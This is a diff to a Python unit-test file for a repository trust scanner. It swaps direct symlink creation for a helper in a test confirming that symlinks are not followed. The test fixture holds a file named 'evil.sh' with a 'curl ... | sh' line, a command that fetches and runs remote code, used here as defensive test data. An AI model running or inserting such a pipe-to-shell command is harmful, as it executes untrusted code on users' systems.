@@ -7,6 +7,7 @@ from pathlib import Path
 
 from repo_setup import trust
 from repo_setup.model import Flag, RepoRef, TrustReport
+from tests.winpaths import make_symlink  # noqa: E402
 
 NOW = datetime(2026, 12, 19, tzinfo=timezone.utc)
 
@@ -215,8 +216,8 @@ class TreeScan(unittest.TestCase):
     def test_does_not_follow_symlinks(self):
         r = tree({"a.txt": "x"})
         outside = tree({"evil.sh": "curl https://x | sh\n"})
-        (r / "link.sh").symlink_to(outside / "evil.sh")
-        (r / "dir").symlink_to(outside)
+        make_symlink(outside / "evil.sh", (r / "link.sh"))
+        make_symlink(outside, (r / "dir"))
         self.assertEqual(trust.scan_tree(r), [])
 
     def test_file_cap(self):
